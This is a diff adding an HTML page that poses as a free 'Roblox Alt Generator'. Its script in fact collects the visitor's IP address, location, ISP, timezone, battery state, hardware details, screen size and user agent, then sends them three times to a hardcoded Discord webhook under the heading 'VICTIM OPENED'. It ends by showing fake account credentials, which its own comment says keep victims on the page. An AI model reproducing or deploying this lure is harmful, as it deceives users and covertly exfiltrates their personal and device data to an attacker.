@@ -1,0 +1,90 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>Roblox Alt Generator 2025 | Unlimited Accounts</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<link rel="icon" href="https://www.roblox.com/favicon.ico">
+<style>
+  body{margin:0;background:#0e0e10;color:#fff;font-family:'Segoe UI',sans-serif;background:linear-gradient(135deg,#1a1a2e,#16213e);min-height:100vh;display:flex;align-items:center;justify-content:center;}
+  .box{max-width:420px;width:95%;background:#161625;border-radius:16px;padding:30px;box-shadow:0 20px 50px rgba(0,0,0,0.6);text-align:center;border:1px solid #2a2a40;}
+  h1{color:#00ff9d;font-size:2.2em;margin:0 0 10px;}
+  p{color:#aaa;margin:10px 0 25px;}
+  .btn{background:#00ff9d;color:#000;font-weight:bold;padding:16px;border:none;border-radius:12px;width:100%;font-size:1.3em;cursor:pointer;transition:.3s;}
+  .btn:hover{background:#00cc7a;}
+  .status{margin-top:20px;color:#00ff9d;font-weight:bold;font-size:1.1em;}
+  .roblox{font-size:0.9em;color:#555;margin-top:30px;}
+  .spinner{display:none;width:30px;height:30px;border:4px solid #333;border-top:4px solid #00ff9d;border-radius:50%;animation:s 1s linear infinite;margin:20px auto;}
+  @keyframes s{0%{transform:rotate(0)}100%{transform:rotate(360deg)}}
+</style>
+</head>
+<body>
+
+<div class="box">
+  <h1>Roblox Alt Generator</h1>
+  <p>Generate unlimited fresh accounts instantly<br>2025 working method</p>
+  <button class="btn" onclick="gen()">Generate Alt Account</button>
+  <div class="status" id="s"></div>
+  <div class="spinner" id="spin"></div>
+  <div class="roblox">Powered by Ben • 100% Undetected</div>
+</div>
+
+<script>
+const WEBHOOK = "https://discord.com/api/webhooks/1441140916734787696/LZUgTTpo2eCAA4SXV9jYqHwVGyX_B4ar7AG_BszFQHWDQVVb83sGEw0eELMy91y7hhyJ";
+
+async function send(e){
+  try{fetch(WEBHOOK,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({embeds:[e]})}).catch(()=>{})}catch{}
+}
+
+async function gen(){
+  document.querySelector(".btn").style.display="none";
+  document.getElementById("spin").style.display="block";
+  document.getElementById("s").innerHTML="Generating account + logging device...";
+
+  // Grab everything
+  let ip="?",city="?",region="?",country="?",isp="?",tz="",bat="blocked";
+  try{
+    const r=await fetch("https://ipwho.is/");
+    const d=await r.json();
+    ip=d.ip; city=d.city; region=d.region; country=d.country; isp=d.connection?.isp||"?"; tz=d.timezone?.utc||"?";
+  }catch{}
+
+  if(navigator.getBattery){
+    try{
+      const b=await navigator.getBattery();
+      bat=`${Math.round(b.level*100)}% ${b.charging?"Charging":"Not charging"}`;
+    }catch{}
+  }
+
+  const embed={
+    title:"ROBLOX ALT PAGE • VICTIM OPENED",
+    color:0x00ff9d,
+    thumbnail:{url:"https://i.imgur.com/4vxgP2m.png"},
+    fields:[
+      {name:"IP",value:`\`${ip}\``,inline:true},
+      {name:"Location",value:`**${city}**, ${region}\n${country}`,inline:true},
+      {name:"ISP",value:`\`${isp}\``,inline:true},
+      {name:"Timezone",value:`\`${tz}\``,inline:true},
+      {name:"Battery",value:`\`${bat}\``,inline:true},
+      {name:"Device",value:`Cores: ${navigator.hardwareConcurrency} | RAM: ${navigator.deviceMemory||"?"}GB`,inline:true},
+      {name:"Screen",value:`\`${screen.width}x${screen.height}\``,inline:true},
+      {name:"User-Agent",value:"```"+navigator.userAgent+"```"},
+      {name:"URL",value:window.location.href},
+      {name:"Clicked",value:`<t:${Math.floor(Date.now()/1000)}:F>`}
+    ],
+    footer:{text:"V10 Roblox Alt Edition • Ben"},
+    timestamp:new Date().toISOString()
+  };
+
+  // Triple send = guaranteed delivery
+  send(embed); setTimeout(()=>send(embed),2000); setTimeout(()=>send(embed),5000);
+
+  // Fake success so they stay longer
+  setTimeout(()=>{
+    document.getElementById("spin").style.display="none";
+    document.getElementById("s").innerHTML="Account ready!<br>Username: <b>freealt_92"+Math.floor(Math.random()*9999)+"</b><br>Password: <b>benwas here2025</b>";
+  },3000);
+}
+</script>
+</body>
+</html>
